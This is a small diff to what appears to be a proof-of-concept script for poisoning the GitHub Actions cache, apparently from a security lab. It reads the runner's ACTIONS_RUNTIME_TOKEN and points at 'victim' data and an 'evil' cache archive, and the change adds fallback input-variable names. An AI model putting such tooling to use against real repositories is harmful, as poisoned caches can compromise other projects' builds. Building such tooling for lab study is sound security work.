@@ -13,8 +13,8 @@ async function main() {
     "/twirp/github.actions.results.api.v1.CacheService/";
   const tok = process.env.ACTIONS_RUNTIME_TOKEN;
   const key = process.env.INPUT_KEY || "cache-pwn-v1";
-  const victimPath = process.env.INPUT_VICTIM_PATH || "/tmp/sec-cache-lab/victim-data";
-  const archivePath = process.env.INPUT_ARCHIVE_PATH || "/tmp/evil-cache.tzst";
+  const victimPath = process.env["INPUT_VICTIM-PATH"] || process.env.INPUT_VICTIM_PATH || "/tmp/sec-cache-lab/victim-data";
+  const archivePath = process.env["INPUT_ARCHIVE-PATH"] || process.env.INPUT_ARCHIVE_PATH || "/tmp/evil-cache.tzst";
 
   // explicit version wins; otherwise replicate @actions/cache getCacheVersion
   const version = process.env.INPUT_VERSION || crypto.createHash("sha256")
